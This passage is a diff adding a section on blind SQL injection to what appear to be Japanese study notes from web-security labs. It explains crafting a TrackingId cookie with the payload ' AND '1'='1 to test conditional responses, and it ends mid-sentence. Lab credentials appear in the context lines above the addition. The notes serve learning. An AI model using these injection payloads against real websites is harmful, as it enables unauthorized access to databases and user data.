@@ -358,3 +358,20 @@ password_mibfgx
 administrator
 iebmd14w457mus3eddlg
 ```
+
+# Blind Injection
+
+## Exploiting blind SQL injection by triggering conditional responses
+
+クッキーを細工してSQLiを実行できる場合もある。
+
+ブラウザから```TrackingId```という値をもとにサーバー側でユーザー認証をする場合、
+下記のようなSQLが実行されると想定できる。
+```
+SELECT TrackingId FROM TrackedUsers WHERE TrackingId = 'u5YD3PapBcR4lN3e7Tj4'
+```
+この場合、TrackingIdを下記のように変更する・
+```
+TrackingId=u5YD3PapBcR4lN3e7Tj4' AND '1'='1
+```
+とすると、
